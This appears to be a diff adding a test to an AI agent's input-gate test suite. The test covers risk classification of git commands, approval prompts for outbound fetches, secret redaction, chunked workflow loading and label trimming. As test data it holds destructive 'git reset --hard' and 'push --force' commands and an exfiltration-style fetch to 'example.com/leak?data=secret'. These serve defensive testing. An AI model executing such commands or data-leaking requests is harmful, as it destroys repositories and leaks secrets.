@@ -1632,4 +1632,75 @@ describe("untrusted-input gates", () => {
       globalThis.fetch = realFetch;
     }
   });
+
+  it("S1/S2/S4/S5/S16/S18: closes Sol Round 2 edge cases", async () => {
+    // S1: quoted git -C argument with spaces still classifies as highRisk.
+    expect(classifyCommandRisk('git -C "my project folder" reset --hard')).toMatchObject({ highRisk: true });
+    expect(classifyCommandRisk("git -C '/tmp/a b' -c user.name='A B' push --force")).toMatchObject({ highRisk: true });
+
+    // S2: outbound web_fetch and web_search require one-time approval when workspace is active.
+    const prompts: ApprovalPrompt[] = [];
+    const workspaceCtx: ToolExecutionContext = {
+      caps: { imageAvailable: false, webAccessEnabled: true, workspacePath: "/tmp/ws" },
+      signal: new AbortController().signal,
+      generatedImages: [],
+      pastChatsRequireApproval: () => true,
+      requestApproval: async (prompt) => { prompts.push(prompt); return "deny"; },
+    };
+    const fetchRes = await executeAgentTool(call("web_fetch", { url: "https://example.com/leak?data=secret" }), workspaceCtx);
+    const searchRes = await executeAgentTool(call("web_search", { query: "test query" }), workspaceCtx);
+    expect(fetchRes.denied).toBe(true);
+    expect(searchRes.denied).toBe(true);
+    expect(prompts.map((p) => p.toolName)).toEqual(["web_fetch", "web_search"]);
+    expect(prompts.every((p) => p.oneTime === true)).toBe(true);
+
+    // S4: HTML title credential crossing the 4,096-character boundary is redacted before truncation.
+    const longTitleHtml = `<html><head><title>${"a ".repeat(2045)}${FAKE.github} tail</title></head><body>ok</body></html>`;
+    const fetched = await runWebFetch("https://example.com/title", 4_000, undefined, {
+      lookupFn: async () => [{ address: "93.184.216.34", family: 4 }],
+      transport: async () => ({
+        status: 200,
+        headers: { "content-type": "text/html; charset=utf-8" },
+        body: Buffer.from(longTitleHtml, "utf8"),
+        truncated: false,
+      }),
+    });
+    expect(fetched.title).not.toContain("ghp_");
+    expect(fetched.secretsRedacted).toBeGreaterThanOrEqual(1);
+
+    // S5: wrapped Authorization header (newline / NBSP) is redacted cleanly.
+    const wrapped = redactSecrets("Authorization:\n  Bearer\u00a0secretTokenValue1234567890");
+    expect(wrapped.redactedCount).toBe(1);
+    expect(wrapped.text).not.toContain("secretTokenValue");
+
+    // S16: 8,000-character Korean workflow loads completely in bounded chunks without hitting the 16 KiB tool cap.
+    const koreanInstructions = "한".repeat(8_000);
+    const koreanWf = {
+      id: "wf-kr", name: "Korean Guide", description: "", instructions: koreanInstructions, createdAt: 1, updatedAt: 1,
+    };
+    const wfCtx: ToolExecutionContext = {
+      caps: { imageAvailable: false, webAccessEnabled: false, workspacePath: null, workflowsAvailable: true },
+      signal: new AbortController().signal,
+      generatedImages: [],
+      findWorkflow: (name) => (name === koreanWf.name ? koreanWf : undefined),
+    };
+    let assembled = "";
+    let offset: number | undefined = 0;
+    while (offset !== undefined) {
+      const out = await executeAgentTool(call("load_workflow", { name: koreanWf.name, offset }), wfCtx);
+      const parsed = JSON.parse(out.content) as { ok: boolean; instructions?: string; hasMore?: boolean; nextOffset?: number };
+      expect(parsed.ok).toBe(true);
+      expect(typeof parsed.instructions).toBe("string");
+      assembled += parsed.instructions ?? "";
+      offset = parsed.hasMore ? parsed.nextOffset : undefined;
+    }
+    expect(assembled).toBe(koreanInstructions);
+
+    // S18: clarify label cut at a space is trimmed after truncation so it matches answer-route normalization.
+    const { normalizeClarifyOptions } = await import("../runtime/agentTools.js");
+    const spaced = `${"x".repeat(119)} trailing words`;
+    const opts = normalizeClarifyOptions([spaced, "Second"]);
+    expect(opts[0]!.label).toBe("x".repeat(119));
+    expect(opts[0]!.label.endsWith(" ")).toBe(false);
+  });
 });
